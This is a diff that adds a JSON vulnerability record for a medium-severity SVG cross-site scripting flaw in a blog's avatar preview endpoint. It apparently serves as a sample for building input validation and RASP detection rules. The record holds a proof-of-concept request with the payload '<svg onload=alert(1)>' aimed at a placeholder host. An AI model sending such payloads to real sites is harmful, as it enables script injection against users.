@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0043",
+  "vuln_type": "xss",
+  "cwe": "CWE-79",
+  "title": "头像上传预览接口 SVG XSS",
+  "severity": "medium",
+  "target": {"scheme": "https", "host": "blog.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://blog.example.com/avatar/preview?svg=%3Csvg%20onload%3Dalert%281%29%3E",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://blog.example.com/"
+    },
+    "query": {"svg": "<svg onload=alert(1)>"},
+    "client_ip": "203.0.113.103"
+  },
+  "description": "边界样本：SVG 事件载荷，alert 特征匹配生成参数校验与 RASP 检测规则"
+}
